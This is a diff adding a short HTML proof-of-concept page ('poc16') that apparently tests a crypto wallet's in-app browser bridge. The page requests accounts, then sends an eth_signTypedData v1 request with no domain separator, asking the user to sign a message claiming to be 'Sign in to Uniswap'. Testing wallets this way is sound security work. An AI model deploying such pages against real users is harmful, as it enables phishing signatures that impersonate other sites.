@@ -1,0 +1,32 @@
+<!doctype html>
+<html><head><meta charset="utf-8"><title>poc16 typed data v1</title></head>
+<body>
+<h3>poc16 — eth_signTypedData (v1, no domain separator)</h3>
+<pre id="log"></pre>
+<script>
+const log = (m) => { document.getElementById('log').textContent += m + "\n"; };
+const A = "0xB849E24167c39F2e78c632E556ad5A7323721ff8";
+let id = 1600;
+function rpc(method, params) {
+  return new Promise((res) => {
+    const myId = ++id;
+    const h = (e) => { const d = JSON.parse(e.data); if (d.id === myId) { window.removeEventListener('message', h); res(d); } };
+    window.addEventListener('message', h);
+    jsBridge.postEvmMessage(JSON.stringify({ id: myId, method, params }));
+    setTimeout(() => res({ timeout: true }), 25000);
+  });
+}
+(async () => {
+  log("origin=" + location.origin + " bridge=" + typeof window.jsBridge);
+  log("accounts=" + JSON.stringify(await rpc("eth_requestAccounts", [])));
+  // EIP-712 v1: array of {type,name,value}, no domain separator at all
+  const v1 = [
+    { type: "string", name: "Message", value: "Sign in to Uniswap" },
+    { type: "uint256", name: "nonce", value: "1" }
+  ];
+  log("sending eth_signTypedData v1");
+  const r = await rpc("eth_signTypedData", [v1, A]);
+  log("v1=" + JSON.stringify(r));
+})();
+</script>
+</body></html>
